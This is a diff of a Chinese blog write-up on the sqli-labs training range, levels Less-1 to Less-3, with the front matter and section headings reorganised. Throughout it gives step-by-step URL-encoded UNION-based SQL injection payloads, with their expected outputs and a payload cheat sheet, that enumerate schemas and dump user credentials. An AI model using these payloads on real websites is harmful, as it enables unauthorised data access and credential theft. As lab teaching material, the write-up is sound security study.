@@ -1,15 +1,10 @@
-# sql-labs Less-1
-
-- 日期：2026-11-19
-
-| 字符 | 编码 | 说明 |
-|---|---|---|
-| `'` | `%27` | 单引号，用来闭合 SQL 字符串 |
-| 空格 | `%20` | 避免 HackBar 把 `+` 转成 `%2B` |
-| `-- ` | `--%20` | MySQL 行注释，`--` 后必须有空白 |
-
-不要用 `+` 表示空格，也不要用 `#` 当注释。原因见第 6 节。
-
+---
+title: sql-labs训练
+date: 2026-12-03
+category: web学习
+cover: uploads/sql-lab/1.jpg
+preview: uploads/sql-lab/1.jpg
+---
 ## 1. 准备环境
 
 ### 1.1 安装 HackBar
@@ -46,13 +41,9 @@ http://sql-lab/Less-1/?id=1
 - 顶部的 URL 输入框（有的版本叫 `Load URL`）：放完整 URL。
 - `Execute`（或 `Send`）按钮：发送请求。
 
-有的版本还有 `Split URL`、`Post data`、`URL Encode` 等按钮。本题是 GET，只需要 URL 输入框和 Execute。
+有的版本还有 `Split URL`、`Post data`、`URL Encode` 等按钮。
 
-如果面板上有自动编码开关，先关掉，再粘贴本文已经编码好的 URL，避免二次编码。
-
-## 2. 十步通关
-
-每一步都从 HackBar 的 URL 输入框开始：清空旧内容，粘贴新 URL，点 Execute。响应会显示在浏览器里（版本不同，可能刷新当前页或新开标签页）。
+## Less-1
 
 ### 第 1 步：建立正常基线
 
@@ -245,8 +236,9 @@ WHERE table_schema = database()
 | where table_schema=database() | 只查当前库（也就是 security）的表 |
 | --%20 | 注释掉尾部残留的 ' LIMIT 0,1 |
 
+***为什么结果出现在 Password 那一行***
+
 ``` sql
-为什么结果出现在 Password 那一行
 
 UNION 的列名沿用第一条 SELECT。第一条是 SELECT * FROM users，列名依次是 id, username, password。所以合并后的三列是：
 
@@ -300,7 +292,6 @@ MySQL 先算 FROM 和 WHERE，再算 SELECT 的表达式，然后做 UNION 合�
 一句话总结：这条 payload 先让原查询查空，再用 UNION 伪造一行三列的结果，把 information_schema.tables 里当前库的表名聚合成一个字符串塞进第 3 列，最后用注释去掉 LIMIT，让页面把这一行当成正常用户信息打印出来。
 ```
 
-
 ### 第 8 步：列出 users 表的字段
 
 粘贴：
@@ -328,6 +319,8 @@ Your Password:id,username,password
 http://sql-lab/Less-1/?id=-1%27%20union%20select%201,group_concat(username,0x3a,password),3%20from%20users--%20
 ```
 
+`group_concat(username,0x3a,password)` 把同一行的用户名和密码用冒号拼在一起，行与行之间默认用逗号分隔，一次查询就能把整张表塞进一个单元格。`0x3a` 是冒号。
+
 点 Execute。
 
 预期页面：
@@ -339,49 +332,7 @@ dhakkan:dumbo,admin4:admin4
 Your Password:3
 ```
 
-为什么：`group_concat(username,0x3a,password)` 把同一行的用户名和密码用冒号拼在一起，行与行之间默认用逗号分隔，一次查询就能把整张表塞进一个单元格。`0x3a` 是冒号。
-
-至此 Less-1 完成。要拿的目标账号是 `admin:admin`。
-
-### 第 10 步（可选）：flag 不在 users 表时
-
-如果靶场把 flag 放在别的库，先枚举所有库：
-
-```
-http://sql-lab/Less-1/?id=-1%27%20union%20select%201,2,group_concat(schema_name)%20from%20information_schema.schemata--%20
-```
-
-拿到库名后，把第 7、8、9 步里的 `database()` 换成具体库名，重复“表 → 列 → 数据”的流程。
-
-## 3. 在 HackBar 里抓证据
-
-HackBar 只显示页面内容，看不到状态行和响应头。写 WP 需要这些字段时，用浏览器开发者工具：
-
-1. 按 F12 打开开发者工具。
-2. 切到 Network（网络）面板。
-3. 勾选 Preserve log（保留日志）。
-4. 在 HackBar 里点一次 Execute。
-5. 在 Network 列表里点最新那条请求。
-6. 看 Headers → Response Headers，记录 `Content-Length`。
-7. 看 Response 标签，复制响应正文。
-8. 右键请求 → Copy → Copy as cURL，可以得到这次请求的完整原文。
-
-本文实际跑出来的长度：
-
-| 步骤 | 长度 | 关键回显 |
-|---|---|---|
-| 正常页 `id=1` | 721 | Dumb / Dumb |
-| 单引号报错 | 830 | `near ''1'' LIMIT 0,1'` |
-| 注释恢复 | 721 | Dumb / Dumb |
-| `order by 3` | 721 | Dumb / Dumb |
-| `order by 4` | 706 | 无登录行，报错 |
-| `union 1,2,3` | 715 | 2 / 3 |
-| `database(),version()` | 727 | security / 5.7.26 |
-| 列表 | 743 | emails,referers,uagents,users |
-| 列字段 | 734 | id,username,password |
-| 拖数据 | 902 | 14 组账号密码 |
-
-## 4. 原理
+### 原理
 
 后端等价代码：
 
@@ -405,7 +356,7 @@ SQL 引擎先做词法分析和语法分析，再执行。正常输入 `1` 时�
 - 页面只打印第 2、3 列，所以数据必须放在这两个位置。
 - 页面回显 `mysql_error()`，所以语法错误、列数错误都能直接看到；没有错误回显时只能改用布尔盲注或时间盲注。
 
-## 5. 常见问题排查
+### 常见问题排查
 
 | 现象 | 原因 | 处理 |
 |---|---|---|
@@ -420,7 +371,7 @@ SQL 引擎先做词法分析和语法分析，再执行。正常输入 `1` 时�
 | `Unknown column '4'` | 正常现象 | 说明列数是 3，继续下一步 |
 
 
-## 附录：全部 payload 速查
+### 全部 payload 速查
 
 | 目的 | URL |
 |---|---|
@@ -436,110 +387,4 @@ SQL 引擎先做词法分析和语法分析，再执行。正常输入 `1` 时�
 | 拖数据 | `http://sql-lab/Less-1/?id=-1%27%20union%20select%201,group_concat(username,0x3a,password),3%20from%20users--%20` |
 | 枚举所有库 | `http://sql-lab/Less-1/?id=-1%27%20union%20select%201,2,group_concat(schema_name)%20from%20information_schema.schemata--%20` |
 
-![alt text](sqli-less1-call-chain.png)
-
-
-# sql-labs Less-2
-- 2026-12-1
-## ?id=1'
-首先尝试了这个 返回 `'' LIMIT 0,1' at line 1` 注意最前面的两个 **''** 说明这道题相较于上一道题目只是 `$id` 外面添加了一层'' 所以才出现了上述的结果
-综上 我们不用在考虑加上`%27`也就是'了
-想要得到密码就是 把上一道题最后一个payload将%27删掉就可以了
-
-![alt text](image.png)
-
-# sql-labs Less-3
-- 2026-12-2
-## 先尝试了一下 http://sql-lab/Less-3/?id=1--%20
-页面回显
-Welcome    Dhakkan
-Your Login name:Dumb
-Your Password:Dumb
-说明：-- 还在字符串里面，并没有开始注释
-于是猜测这一行的代码应该是 `SELECT * FROM users WHERE id=('$id') LIMIT 0,1`
-输入 `id=1--%20 `
-带入sql后成为 `SELECT * FROM users WHERE id=('1-- ') LIMIT 0,1`
-MySQL 看到的是：`WHERE id = '1-- '`
-而 id 是整数列。MySQL 在做比较时会把字符串转换成数字，读取前面的数字部分：`1-- `  →  1 最终查到了 id=1 的 Dumb 用户
-## 接着尝试了 `http://sql-lab/Less-3/?id=-1%27%29%20UNION%20SELECT%201,2,3--%20`
-现在页面显示：
-
-Your Login name: 2
-Your Password: 3
-
-说明 UNION SELECT 1,2,3 成功了：第 2 列会显示成用户名，第 3 列会显示成密码位置。数字 2、3 只是占位标记，接下来把它们替换成真正的查询函数
-
-先确认当前连接实际使用的是 security 库，并确认数据库版本；这能验证 database() 和 version() 能正常回显，再继续枚举表名。
-
-## /Less-3/?id=-1%27%29%20UNION%20SELECT%201,database(),version()--%20
-`-1') UNION SELECT 1,database(),version()--`
-回显
-Welcome    Dhakkan
-Your Login name:security
-Your Password:5.7.26
-security 是当前数据库名
-
-## 读取表名 /Less-3/?id=-1%27%29%20UNION%20SELECT%201,group_concat(table_name),3%20FROM%20information_schema.tables%20WHERE%20table_schema=database()--%20
-解码之后得到
-``` sql
--1') UNION SELECT 1,group_concat(table_name),3
-FROM information_schema.tables
-WHERE table_schema=database()-- 
-```
-回显
-Welcome    Dhakkan
-Your Login name:emails,referers,uagents,users
-Your Password:3
-
-重点是找到 `users` 表
-
-在MySQL数据库管理系统中，`TABLE_SCHEMA`代表了数据库的逻辑结构和组织方式。`TABLE_SCHEMA`通常指的是数据库的名称，是`MySQL`中用于组织和管理表、视图、存储过程等数据库对象的顶层结构 database()是一个SQL函数，用于返回当前使用的数据库的名称
-
-![alt text](image-1.png)
-
-## 再读取 users 的字段名 /Less-3/?id=-1%27%29%20UNION%20SELECT%201,group_concat(column_name),3%20FROM%20information_schema.columns%20WHERE%20table_schema=database()%20AND%20table_name=%27users%27--%20
-解码后：
-
--1') UNION SELECT 1,group_concat(column_name),3
-FROM information_schema.columns
-WHERE table_schema=database()
-  AND table_name='users'--
-
-用图书馆/物业档案做比喻
-
-把 MySQL 想成一栋大楼：
-
-| 比喻 | SQL 里的东西 |
-|---|---|
-| 大楼的物业档案室 | information_schema |
-| 档案室里的一本“房间物品登记册” | columns |
-| 这张登记卡属于哪一栋楼/哪个数据库 | TABLE_SCHEMA |
-| 属于哪个房间/哪张表 | TABLE_NAME |
-| 房间里有什么物品/哪个字段 | COLUMN_NAME |
-| “我现在所在的这栋楼” | database() |
-
-所以这段 SQL 的意思是：
-
-> 打开物业档案室里的“字段登记册”，只找当前这栋楼里、名叫 users 的那个房间，把这个房间里所有物品的名字列出来。
-
-回显
-
-Welcome    Dhakkan
-Your Login name:id,username,password
-Your Password:3
-
-## 最后读取账号密码 /Less-3/?id=-1%27%29%20UNION%20SELECT%201,group_concat(concat(username,0x3a,password)),3%20FROM%20users--%20
-
-解码后：
-
--1') UNION SELECT 1,group_concat(concat(username,0x3a,password)),3
-FROM users-- 
-
-0x3a 是冒号，concat() 把用户名和密码拼成：
-username:password
-group_concat() 再把多行合并成一行，因为页面只显示一行。
-
-![alt text](image-3.png)
-
-
-
+![具体流程](../assets/uploads/sql-lab/sqli-less1-call-chain.png)
